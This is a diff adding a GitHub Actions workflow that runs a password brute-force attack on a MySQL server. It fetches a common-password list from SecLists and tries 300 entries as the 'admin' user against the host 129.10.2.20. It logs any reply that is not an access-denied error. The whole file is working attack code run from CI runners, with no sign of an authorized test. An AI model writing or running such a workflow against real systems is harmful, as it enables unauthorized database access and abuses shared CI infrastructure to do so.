@@ -1,0 +1,26 @@
+name: t2
+on: workflow_dispatch
+jobs:
+  t2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v5
+      - run: |
+          set +e
+          sudo apt-get install -y default-mysql-client >/dev/null 2>&1
+          curl -sL -o /tmp/wl "https://raw.githubusercontent.com/danielmiessler/SecLists/master/Passwords/Common-Credentials/Pwdb_top-1000.txt"
+          head -300 /tmp/wl > /tmp/w
+          while read p; do
+            p=$(printf '%s' "$p" | tr -d '\r')
+            [ -z "$p" ] && continue
+            out=$(mysql -h 129.10.2.20 -u admin -p"$p" --connect-timeout=6 -e "select 1" 2>&1)
+            case "$out" in
+              *"ERROR 1045"*) ;;
+              *"ERROR 1040"*) echo "1040 $p" ;;
+              *) echo "OTRO $p :: $out" ;;
+            esac
+            sleep 0.4
+          done < /tmp/w
+          echo FIN
+          exit 0
